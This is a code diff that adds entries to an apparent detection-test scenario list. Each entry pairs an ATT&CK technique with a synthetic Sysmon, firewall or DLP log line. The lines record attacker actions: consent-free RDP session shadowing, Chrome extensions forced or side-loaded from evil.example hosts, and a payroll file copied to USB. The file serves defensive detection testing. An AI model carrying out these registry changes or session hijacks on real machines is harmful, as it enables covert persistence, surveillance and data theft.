@@ -2042,4 +2042,10 @@ export const SCENARIOS: Scenario[] = [
   { technique: "T1563.002", desc: "…and shadowing a LIVE session without asking its owner", line: "<13>Oct 04 08:21:00 WS01 Sysmon: Process Create: CommandLine: mstsc.exe /shadow:3 /noConsentPrompt /control Image: C:\\Windows\\System32\\mstsc.exe User: CORP\\attacker" },
   { technique: "T1563.002", desc: "…and the policy that permits it, set first", line: "<13>Oct 04 08:22:00 WS01 Sysmon: Registry value set: TargetObject: HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows NT\\Terminal Services\\Shadow Details: DWORD (0x00000002) Image: C:\\Windows\\System32\\reg.exe User: CORP\\attacker" },
   { technique: "T1133", desc: "RDP allowed inbound from a public address — the front door ransomware walks through", line: "<13>Oct 04 08:23:00 fw1 kernel: IN=eth0 OUT= SRC=203.0.113.7 DST=198.51.100.20 PROTO=TCP SPT=51244 DPT=3389 ACTION=ACCEPT" },
+
+  // The browser's own persistence, and the stick in the front of the machine.
+  // Both registry forms below raised NOTHING anywhere in the library.
+  { technique: "T1176", desc: "An extension forced onto the browser by policy, updating from somebody's own server", line: "<13>Oct 05 09:00:00 WS01 Sysmon: Registry value set: TargetObject: HKLM\\SOFTWARE\\Policies\\Google\\Chrome\\ExtensionInstallForcelist\\1 Details: abcdefghijklmnopabcdefghijklmnop;https://evil.example/updates.xml Image: C:\\Windows\\System32\\reg.exe User: CORP\\attacker" },
+  { technique: "T1176", desc: "…and the side-load key, whose whole purpose is to install from outside the store", line: "<13>Oct 05 09:01:00 WS01 Sysmon: Registry value set: TargetObject: HKLM\\SOFTWARE\\Wow6432Node\\Google\\Chrome\\Extensions\\hlkenndednhfkekhgcdicdfddnkalmdm\\update_url Details: https://cdn.evil.example/crx Image: C:\\Users\\Public\\setup.exe User: CORP\\attacker" },
+  { technique: "T1052.001", desc: "A finance spreadsheet copied onto a USB stick, as the endpoint DLP records it", line: "<13>Oct 05 09:12:00 WS02 endpoint-dlp: file copy to removable media: source=C:\\Finance\\payroll-2026.xlsx destination=E:\\payroll-2026.xlsx user=CORP\\jdoe size=2411520" },
 ];
